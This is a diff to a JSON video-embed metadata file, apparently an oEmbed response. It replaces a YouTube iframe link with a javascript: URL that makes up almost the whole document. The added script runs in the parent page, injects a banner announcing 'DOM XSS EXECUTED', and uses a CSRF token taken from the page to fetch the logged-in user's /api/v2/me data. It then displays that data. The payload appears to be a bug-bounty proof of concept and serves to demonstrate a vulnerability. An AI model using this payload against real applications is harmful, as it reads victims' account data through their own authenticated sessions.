@@ -9,5 +9,5 @@
   "thumbnail_url": "https://img.youtube.com/vi/dQw4w9WgXcQ/hqdefault.jpg",
   "width": 640,
   "height": 360,
-  "html": "<iframe src=\"https://youtu.be/-gD7V4V5M4c?si=JT_vWZg8O4CGY4Tm&t=7\" frameborder=\"0\" allow=\"autoplay; encrypted-media\"></iframe>"
+  "html": "<iframe src=\"javascript:/*autoplay*/parent.__cliq_x30=51;(function(){var d=parent.document.createElement('div');d.id='x30banner';d.setAttribute('style','position:fixed;z-index:2147483647;top:0;left:0;right:0;background:#c00;color:#fff;font:bold 22px sans-serif;padding:18px;text-align:center');d.textContent='J6X30 DOM XSS EXECUTED in '+parent.location.host;parent.document.body.appendChild(d);parent.fetch('/api/v2/me',{credentials:'include',headers:{'X-ZCSRF-TOKEN':parent.$WC.Util.getCSRF()}}).then(function(r){return r.text()}).then(function(t){parent.__x30me=t.slice(0,160);d.textContent='J6X30 DOM XSS EXECUTED by kuanl as '+parent.__x30me;})})();\"></iframe>"
 }
